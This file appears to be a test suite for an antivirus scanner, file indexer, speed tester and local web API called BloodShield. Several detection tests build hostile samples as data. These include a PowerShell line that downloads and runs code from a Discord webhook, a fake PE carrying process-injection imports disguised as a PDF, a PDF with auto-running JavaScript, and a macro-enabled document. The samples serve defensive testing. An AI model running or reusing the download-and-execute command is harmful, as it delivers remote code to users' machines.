@@ -1,0 +1,310 @@
+/// Comprehensive test suite for BloodShield (Antivirus Scanner, File Indexer,
+/// Speed Test Engine, and Local HTTP Control Center API).
+namespace bloodshield
+
+test "scanner detects clean pdf cleanly" {
+    provide { std.sys.Clock.Fixed } {
+        let pdf = std.bytes.of_str("%PDF-1.7\n1 0 obj\n<< /Type /Catalog >>\nendobj\n%%EOF\n")
+        let report = analyze_bytes("syllabus.pdf", "syllabus.pdf", pdf.view_of())
+        assert report.detected_category == "pdf"
+        assert report.verdict == "CLEAN"
+        assert report.risk_score == 0
+        assert !report.extension_mismatch
+        assert report.sha256.len() == 64
+    }
+}
+
+test "scanner flags eicar antivirus test signature as dangerous" {
+    provide { std.sys.Clock.Fixed } {
+        let eicar = std.bytes.of_str("X5O!P%@AP[4\\PZX54(P^)7CC)7}$$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$$H+H*")
+        let report = analyze_bytes("eicar.com", "eicar.com", eicar.view_of())
+        assert report.verdict == "DANGEROUS"
+        assert report.risk_score == 100
+        assert report.findings.len() >= 1
+    }
+}
+
+test "scanner catches spoofed PE executable disguised as pdf with injection APIs" {
+    provide { std.sys.Clock.Fixed } {
+        let b = std.bytes.Bytes.new()
+        // Minimal MZ + PE header at offset 64
+        b.push_byte(0x4Du8)
+        b.push_byte(0x5Au8)
+        for _ in 2..60 { b.push_byte(0u8) }
+        b.push_u32_le(64u32)
+        // PE\0\0
+        b.push_byte(0x50u8)
+        b.push_byte(0x45u8)
+        b.push_byte(0u8)
+        b.push_byte(0u8)
+        // Machine x86-64
+        b.push_u16_le(0x8664u16)
+        // 1 section
+        b.push_u16_le(1u16)
+        // Timestamp + symtable + numsyms (12 bytes)
+        for _ in 0..12 { b.push_byte(0u8) }
+        // Optional header size = 0, Characteristics = executable
+        b.push_u16_le(0u16)
+        b.push_u16_le(0x0002u16)
+        // Section header: UPX0 (40 bytes)
+        b.push_str("UPX0")
+        for _ in 0..36 { b.push_byte(0u8) }
+        // Suspicious Win32 process-injection imports
+        b.push_str("VirtualAllocEx WriteProcessMemory CreateRemoteThread")
+
+        let report = analyze_bytes("invoice.pdf", "C:\\Downloads\\invoice.pdf", b.view_of())
+        assert report.detected_category == "exe"
+        assert report.extension_mismatch
+        assert report.verdict == "DANGEROUS"
+        assert report.risk_score >= 85
+        assert report.pe_info is .Some(_)
+    }
+}
+
+test "scanner catches double extension masquerade" {
+    assert has_double_extension("salary_report.pdf.exe")
+    assert has_double_extension("photo.jpg.scr")
+    assert !has_double_extension("archive.tar.gz")
+    assert !has_double_extension("notes.pdf")
+}
+
+test "scanner detects pdf with embedded javascript and openaction" {
+    provide { std.sys.Clock.Fixed } {
+        let evil_pdf = std.bytes.of_str("%PDF-1.7\n<< /OpenAction << /S /JavaScript /JS (app.alert(1)) >> >>")
+        let report = analyze_bytes("form.pdf", "form.pdf", evil_pdf.view_of())
+        assert report.detected_category == "pdf"
+        assert report.risk_score >= 60
+        assert report.verdict == "SUSPICIOUS" || report.verdict == "DANGEROUS"
+    }
+}
+
+test "scanner detects docx with vba macros" {
+    provide { std.sys.Clock.Fixed } {
+        let b = std.bytes.Bytes.new()
+        b.push_bytes([0x50u8, 0x4Bu8, 0x03u8, 0x04u8])
+        b.push_str("word/document.xml ... word/vbaProject.bin ... AutoOpen")
+        let report = analyze_bytes("contract.docm", "contract.docm", b.view_of())
+        assert report.detected_category == "word"
+        assert report.risk_score >= 35
+    }
+}
+
+test "scanner detects powershell dropper script" {
+    provide { std.sys.Clock.Fixed } {
+        let ps = std.bytes.of_str("powershell -EncodedCommand SQBFAFgA Invoke-Expression (New-Object Net.WebClient).DownloadString('https://discord.com/api/webhooks/123')")
+        let report = analyze_bytes("update.ps1", "update.ps1", ps.view_of())
+        assert report.detected_category == "script"
+        assert report.verdict == "DANGEROUS"
+        assert report.risk_score >= 70
+    }
+}
+
+test "scanner detects rar5 and 7z magic bytes" {
+    let rar5: [u8; 10] = [0x52u8, 0x61u8, 0x72u8, 0x21u8, 0x1Au8, 0x07u8, 0x01u8, 0x00u8, 0x01u8, 0x02u8]
+    let (rtype, rcat) = detect_magic_type(rar5, "rar")
+    assert rtype == "RAR5 Archive"
+    assert rcat == "archive"
+}
+
+test "indexer search filters pdfs word rar and sorts by size" {
+    provide { std.sys.Clock.Fixed } {
+        let idx = FileIndex {
+            root: "C:\\Users\\Demo",
+            total_files: 5,
+            total_dirs: 2,
+            skipped_dirs: 0,
+            total_bytes: 1850,
+            total_human: "1.8 KB",
+            index_time_ms: 1,
+            counts: CategoryCounts {
+                pdf: 2,
+                word: 1,
+                archive: 2,
+                rar: 1,
+                exe: 0,
+                image: 0,
+                video: 0,
+                audio: 0,
+                code: 0,
+                other: 0,
+            },
+            entries: [
+                FileEntry { name: "small.pdf", path: "C:\\Users\\Demo\\small.pdf", ext: "pdf", category: "pdf", size_bytes: 100, size_human: "100 B", modified_ns: 10 },
+                FileEntry { name: "book.pdf", path: "C:\\Users\\Demo\\book.pdf", ext: "pdf", category: "pdf", size_bytes: 900, size_human: "900 B", modified_ns: 20 },
+                FileEntry { name: "cv.docx", path: "C:\\Users\\Demo\\cv.docx", ext: "docx", category: "word", size_bytes: 300, size_human: "300 B", modified_ns: 30 },
+                FileEntry { name: "backup.rar", path: "C:\\Users\\Demo\\backup.rar", ext: "rar", category: "archive", size_bytes: 400, size_human: "400 B", modified_ns: 40 },
+                FileEntry { name: "tools.zip", path: "C:\\Users\\Demo\\tools.zip", ext: "zip", category: "archive", size_bytes: 150, size_human: "150 B", modified_ns: 50 },
+            ],
+        }
+
+        let pdfs = search_index(idx, SearchQuery { category: "pdf", sort: "size_desc" })
+        assert pdfs.matched_count == 2
+        assert pdfs.items[0].name == "book.pdf"
+        assert pdfs.items[1].name == "small.pdf"
+
+        let words = search_index(idx, SearchQuery { category: "word" })
+        assert words.matched_count == 1
+        assert words.items[0].name == "cv.docx"
+
+        let rars = search_index(idx, SearchQuery { category: "rar" })
+        assert rars.matched_count == 1
+        assert rars.items[0].name == "backup.rar"
+
+        let archives = search_index(idx, SearchQuery { category: "archive", sort: "size_asc" })
+        assert archives.matched_count == 2
+        assert archives.items[0].name == "tools.zip"
+        assert archives.items[1].name == "backup.rar"
+
+        let by_query = search_index(idx, SearchQuery { text: "BOOK" })
+        assert by_query.matched_count == 1
+        assert by_query.items[0].name == "book.pdf"
+    }
+}
+
+test "speedtest math and ratings are exact" {
+    assert compute_mbps_x100(10_000_000, 1_000_000_000) == 8000
+    assert compute_mbps_x100(12_500_000, 500_000_000) == 20_000
+    assert format_fixed2(8000) == "80.00"
+    assert format_fixed2(505) == "5.05"
+    assert rate_speed(25_000) == "ULTRA FAST"
+    assert rate_speed(8_000) == "FAST"
+    assert rate_speed(3_500) == "GOOD"
+    assert rate_speed(1_500) == "MODERATE"
+    assert rate_speed(500) == "SLOW"
+}
+
+test "indexer finds all pdfs word docs rar files and sorts by size" {
+    provide { std.sys.Clock.Fixed, std.sys.MemFs } {
+        std.sys.Fs.create_dir("/work")?
+        std.sys.Fs.create_dir("/work/docs")?
+        std.sys.Fs.create_dir("/work/archives")?
+
+        std.sys.write_text("/work/docs/tiny.pdf", "small")?
+        std.sys.write_text("/work/docs/big_book.pdf", "01234567890123456789012345678901234567890123456789")?
+        std.sys.write_text("/work/docs/cv.docx", "word doc content here")?
+        std.sys.write_text("/work/docs/thesis.doc", "older word doc")?
+        std.sys.write_text("/work/archives/backup.rar", "rar archive bytes 12345678901234567890")?
+        std.sys.write_text("/work/archives/tools.zip", "zip bytes")?
+
+        let idx = build_index("/work", 1000)
+        assert idx.total_files == 6
+        assert idx.counts.pdf == 2
+        assert idx.counts.word == 2
+        assert idx.counts.rar == 1
+        assert idx.counts.archive == 2
+
+        // Find all PDFs sorted largest first
+        let pdfs = search_index(idx, SearchQuery { category: "pdf", sort: "size_desc" })
+        assert pdfs.matched_count == 2
+        assert pdfs.items[0].name == "big_book.pdf"
+        assert pdfs.items[1].name == "tiny.pdf"
+
+        // Find all Word docs
+        let words = search_index(idx, SearchQuery { category: "word", sort: "name" })
+        assert words.matched_count == 2
+        assert words.items[0].name == "cv.docx"
+        assert words.items[1].name == "thesis.doc"
+
+        // Find RAR only
+        let rars = search_index(idx, SearchQuery { category: "rar" })
+        assert rars.matched_count == 1
+        assert rars.items[0].name == "backup.rar"
+
+        // Sort all files by size ascending
+        let smallest = search_index(idx, SearchQuery { sort: "size_asc" })
+        assert smallest.items[0].name == "tiny.pdf"
+
+        // Save and reload index cache JSON
+        save_index(idx, "/work/cache.json")?
+        let reloaded = load_index("/work/cache.json")?
+        assert reloaded.total_files == 6
+        assert reloaded.counts.rar == 1
+    }
+}
+
+test "speedtest engine parses cloudflare meta and computes mbps" {
+    assert compute_mbps_x100(10_000_000, 1_000_000_000) == 8000
+    assert format_fixed2(8000) == "80.00"
+    assert rate_speed(25_000) == "ULTRA FAST"
+    assert rate_speed(8_000) == "FAST"
+
+    let meta_json = std.bytes.of_str("{\"clientIp\":\"197.55.10.2\",\"asOrganization\":\"Telecom Egypt\",\"city\":\"Mansoura\",\"country\":\"EG\",\"colo\":\"CAI\"}")
+    let dl_payload = Vec.filled<u8>(1_000_000, 0x61u8)
+    let stub = http.ClientStubConfig {
+        routes: [
+            http.StubRoute {
+                matcher: http.StubMatch.Exact { path: "/meta" },
+                reply: http.StubReply.Ok { status: 200u16, body: move meta_json },
+            },
+            http.StubRoute {
+                matcher: http.StubMatch.Target { target: "/__down?bytes=0" },
+                reply: http.StubReply.Ok { status: 200u16, body: [] },
+            },
+            http.StubRoute {
+                matcher: http.StubMatch.Prefix { prefix: "/__down" },
+                reply: http.StubReply.Ok { status: 200u16, body: move dl_payload },
+            },
+            http.StubRoute {
+                matcher: http.StubMatch.Exact { path: "/__up" },
+                reply: http.StubReply.Ok { status: 200u16, body: [] },
+            },
+        ],
+    }
+
+    provide { std.sys.Clock.Fixed, http.Client.Stub(move stub) } {
+        let res = run_speedtest(1, 1, "http://speed.test")
+        assert res.ok
+        assert res.isp == "Telecom Egypt"
+        assert res.location == "Mansoura, EG"
+        assert res.server_colo == "CAI"
+        assert res.downloaded_bytes == 1_000_000
+        assert res.uploaded_bytes == 1_000_000
+    }
+}
+
+test "webui serves html dashboard and json scan and file search endpoints" {
+    let stub = http.ClientStubConfig {}
+    provide { std.sys.Clock.Fixed, std.sys.MemFs, http.Client.Stub(move stub) } {
+        std.sys.Fs.create_dir("/vault")?
+        std.sys.write_text("/vault/lecture.pdf", "%PDF-1.7 lecture notes")?
+        std.sys.write_text("/vault/homework.docx", "word text")?
+        std.sys.write_text("/vault/project.rar", "Rar! archive content")?
+
+        let idx = build_index("/vault", 100)
+        let state = std.sync.Shared.new_mutex<FileIndex>(move idx)
+        defer { std.sync.Shared.release_mutex(move state) }
+
+        provide { BloodShieldApp(state, "") } {
+            // Dashboard HTML
+            let home = http.call_req(http.TestReq.get("/"))
+            assert home.is_ok()
+            assert home.body_text()?.contains("BloodShield")
+
+            // Health JSON
+            let health = http.call_req(http.TestReq.get("/api/health"))
+            assert health.is_ok()
+            let h = health.json<HealthResponse>()?
+            assert h.app == "BloodShield"
+            assert h.indexed_files == 3
+
+            // Upload scan endpoint with EICAR
+            let eicar = std.bytes.of_str("X5O!P%@AP[4\\PZX54(P^)7CC)7}$$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$$H+H*")
+            let scan_res = http.call_req(
+                http.TestReq.post("/api/scan")
+                    .header("X-Filename", "dropper.com")
+                    .body_bytes(eicar.view_of())
+            )
+            assert scan_res.is_ok()
+            let report = scan_res.json<ScanReport>()?
+            assert report.verdict == "DANGEROUS"
+            assert report.risk_score == 100
+
+            // File search endpoint filtering PDFs
+            let files_res = http.call_req(http.TestReq.get("/api/files?category=pdf&sort=size_desc"))
+            assert files_res.is_ok()
+            let found = files_res.json<SearchResult>()?
+            assert found.matched_count == 1
+            assert found.items[0].name == "lecture.pdf"
+        }
+    }
+}
